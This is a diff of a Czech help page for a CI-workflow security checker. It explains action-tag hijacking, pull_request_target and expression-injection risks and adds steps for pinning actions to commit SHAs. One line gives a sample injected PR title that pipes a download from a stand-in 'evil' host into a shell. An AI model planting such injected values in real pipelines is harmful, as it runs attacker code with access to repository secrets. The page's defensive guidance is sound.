@@ -47,6 +47,15 @@ Workflow a konfigurace GitLab CI, Woodpecker a Drone, které nejsou platný YAML
 
 Tag akce (`@v4`) může autor akce – nebo útočník, který převezme jeho účet – kdykoli přesunout na jiný kód, a ten pak běží s přístupem k tvým tajemstvím (případ `tj-actions/changed-files`, 2025). `pull_request_target` běží s právy repa, takže checkout kódu z cizího PR mu tato práva předá. Výraz `${{ … }}` v `run:` se vloží do shellu dřív, než se spustí – název PR `"; curl evil | sh #` se tak vykoná. Self-hosted runner ve veřejném repu nechá cizí PR spustit kód na tvém stroji.
 
+## Co udělá léčba
+
+1. V opravné větvi připne akce v `uses:` na commit SHA zjištěné přes API GitHubu; původní tag nechá v komentáři (`# v4`).
+2. Akci, jejíž SHA zjistit nejde (bez sítě, neznámý tag), nechá beze změny a řekne to v náhledu.
+
+## Co zbývá na tobě
+
+1. Ostatní pravidla (oprávnění tokenu, injekce výrazů do `run:`, `pull_request_target`…) oprav podle postupu níže.
+
 ## Postup
 
 1. **Připni akce na SHA** s tagem v komentáři: `uses: actions/checkout@08eba0b27e820071cde6df949e0beb9ba4906955 # v4`. Léčba to udělá sama, pokud SHA zjistí přes API GitHubu (náhled diffu, commit do větve oprav). Aktualizace pak hlídá Dependabot / Renovate.
